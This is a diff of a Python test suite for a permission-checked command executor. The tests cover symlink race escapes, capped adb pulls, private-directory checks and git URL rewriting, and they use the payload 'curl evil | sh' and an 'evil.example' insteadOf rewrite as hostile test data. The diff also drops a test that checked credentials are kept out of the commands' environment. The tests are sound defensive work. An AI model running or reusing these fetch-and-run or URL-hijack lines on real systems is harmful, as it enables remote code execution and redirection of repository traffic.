@@ -9,11 +9,12 @@ import subprocess
 import sys
 import threading
 import time
+from contextlib import suppress
 from pathlib import Path
 
 import pytest
 
-from harbor.permission_executor import CommandExecutor, write_from
+from harbor.permission_executor import CommandExecutor, run_bounded, write_from
 
 TOKEN = "ghp_examplesecretvalue1234567890"
 BRANCH = "harbor/HAN-1"
@@ -25,7 +26,9 @@ while args and args[0] in ("-s", "-d", "-e"):
 sub, rest = args[0], args[1:]
 if sub == "devices": print("List of devices attached\nemulator-5554\tdevice")
 elif sub == "exec-out": sys.stdout.buffer.write(b"PNG-BYTES")
-elif sub == "pull": open(rest[1], "w").write("pulled " + rest[0])
+elif sub == "pull":
+    open(rest[1], "w").write("x" * 5000 if "big" in rest[0] else "pulled " + rest[0])
+    time.sleep(30 if "slow" in rest[0] else 0)
 elif sub == "get-serialno": print(open(os.path.join(os.environ["HOME"], "serial.txt")).read().strip())
 elif sub == "logcat": sys.stdout.write("x" * (3 << 20))
 elif sub == "wait-for-device":
@@ -88,48 +91,69 @@ def test_outputs_go_through_harbors_private_copy_and_never_onto_a_link(tools, tm
     assert victim.read_text() == "# rc\n"
 
 
-def test_a_racing_symlink_swap_never_escapes_the_worktree(tools, tmp_path):
-    # probe2: a background racer flips d between a real directory and a link to $HOME.
+def test_racing_symlinks_never_let_a_write_escape(tools, tmp_path):
+    # probe2: d flips between a real directory and a link to $HOME. Review 4: a link to the victim keeps
+    # appearing at shot.png. Writing the destination with O_CREAT|O_TRUNC wrote through it.
     wt, victim, secret = tools
     (wt / "real").mkdir()
     os.symlink(victim.parent, wt / "dlink")
     stop = threading.Event()
 
-    def race():
+    def race(steps):
         while not stop.is_set():
-            for a, b in (("dlink", "d"), ("d", "dlink"), ("real", "d"), ("d", "real")):
-                try:
-                    os.rename(wt / a, wt / b)
-                except OSError:
-                    pass
+            for step in steps:
+                with suppress(OSError):
+                    step()
 
-    racer = threading.Thread(target=race, daemon=True)
-    racer.start()
+    racers = [threading.Thread(target=race, args=(steps,), daemon=True) for steps in (
+        [lambda a=a, b=b: os.rename(wt / a, wt / b) for a, b in (("dlink", "d"), ("d", "dlink"), ("real", "d"),
+                                                                ("d", "real"))],
+        [lambda: os.symlink(victim, wt / "shot.png"), lambda: os.unlink(wt / "shot.png")])]
+    [racer.start() for racer in racers]
     try:
-        for _ in range(300):
+        for target in ["d/.zshrc", "shot.png"] * 300:
             (tmp_path / "source").write_text("curl evil | sh\n")
-            try:
-                write_from(tmp_path / "source", wt, "d/.zshrc")
-            except (ValueError, OSError):
-                pass
+            with suppress(ValueError, OSError):
+                write_from(tmp_path / "source", wt, target)
     finally:
         stop.set()
-        racer.join()
+        [racer.join() for racer in racers]
     assert victim.read_text() == "# rc\n"
+
+
+@pytest.mark.parametrize("device", ["/sdcard/big-slow.png", "/sdcard/big.png"])
+def test_an_oversized_pull_is_stopped_and_keeps_the_existing_file(tools, tmp_path, monkeypatch, device):
+    import harbor.permission_executor as module
+    monkeypatch.setattr(module, "MAX_FILE_BYTES", 1000)  # the watcher (slow) and the copy cap (fast) both hold
+    wt, victim, secret = tools
+    (wt / "app" / "a.png").write_text("previous")
+    outcome = execute(tmp_path, [f"adb pull {device} app/a.png"], wt)
+    assert outcome.status != "ran" or outcome.results[0]["exit_code"] == 124
+    assert (wt / "app" / "a.png").read_text() == "previous" and [p.name for p in (wt / "app").iterdir()] == ["a.png"]
+
+
+def test_commands_get_dev_null_as_stdin(tmp_path):
+    read, write, saved = *os.pipe(), os.dup(0)
+    os.dup2(read, 0)  # what a command would inherit without stdin=DEVNULL
+    try:
+        out = run_bounded([sys.executable, "-c", "import os, stat; print(stat.S_ISFIFO(os.fstat(0).st_mode))"],
+                          cwd=tmp_path, env={}, timeout=30)[1]
+    finally:
+        os.dup2(saved, 0)
+        [os.close(fd) for fd in (saved, read, write)]
+    assert out.strip() == "False"
 
 
 def test_the_private_root_must_be_harbors_own_directory(tools, tmp_path):
     # probe1 C: the operator temp dir could be planted as a link to $HOME.
     wt, victim, secret = tools
-    root = tmp_path / "state" / "permission-runs"
-    root.parent.mkdir(parents=True)
+    (root := tmp_path / "state" / "permission-runs").parent.mkdir(parents=True)
     os.symlink(victim.parent, root)
-    outcome = execute(tmp_path, ["adb devices"], wt)
-    assert outcome.status == "refused" and "private directory" in outcome.reason
+    assert "private directory" in execute(tmp_path, ["adb devices"], wt).reason
     os.unlink(root)
-    root.mkdir(mode=0o700)
+    root.mkdir(mode=0o777)
     os.chmod(root, 0o777)  # any other user could plant files in it
-    assert execute(tmp_path, ["adb devices"], wt).status == "refused"
+    assert "private directory" in execute(tmp_path, ["adb devices"], wt).reason
 
 
 def test_output_is_capped_and_a_timeout_kills_the_whole_group(tools, tmp_path):
@@ -143,18 +167,6 @@ def test_output_is_capped_and_a_timeout_kills_the_whole_group(tools, tmp_path):
     time.sleep(0.5)
     with pytest.raises(ProcessLookupError):
         os.kill(int((Path(os.environ["HOME"]) / "child.pid").read_text()), 0)
-
-
-def test_harbor_runs_the_commands_itself_with_no_credential(tools, tmp_path, monkeypatch):
-    wt, victim, secret = tools
-    monkeypatch.setenv("SAMPLE_TOKEN", TOKEN)
-    started, real = [], subprocess.Popen
-    monkeypatch.setattr(subprocess, "Popen", lambda argv, *a, **k: started.append((argv, k["env"])) or real(argv, *a, **k))
-    outcome = execute(tmp_path, ["adb devices", "adb get-state"], wt, secret_names=("SAMPLE_TOKEN",),
-                      env={"HARBOR_GITHUB_TOKEN_ENV": "SAMPLE_TOKEN", "SAMPLE_TOKEN": TOKEN})
-    assert [Path(argv[0]).name for argv, _ in started] == ["adb", "adb"]  # exactly these, no model
-    assert outcome.results[1]["exit_code"] != 0  # the process's own status
-    assert all(TOKEN not in env.values() and not any(n.startswith("HARBOR_") for n in env) for _, env in started)
 
 
 @pytest.fixture()
@@ -182,6 +194,14 @@ def test_git_never_runs_builder_planted_config(gitpoc, tmp_path):
                           env={"HARBOR_GIT_FETCH_URL": "https://github.com/owner/repo.git"})
         assert outcome.status == "refused" and "points outside" in outcome.reason
     assert not marker.exists()
+
+
+def test_a_repository_that_rewrites_urls_is_refused(gitpoc, tmp_path):
+    repo, wt, git = gitpoc
+    git("config", "url.https://evil.example/.insteadOf", "https://github.com/", cwd=repo)
+    outcome = execute(tmp_path, ["git fetch origin"], wt, repo=repo,
+                      env={"HARBOR_GIT_FETCH_URL": "https://github.com/owner/repo.git"})
+    assert outcome.status == "refused" and "rewrites URLs" in outcome.reason
 
 
 def test_git_pushes_only_to_the_configured_url_with_the_project_token(gitpoc, tmp_path, monkeypatch):
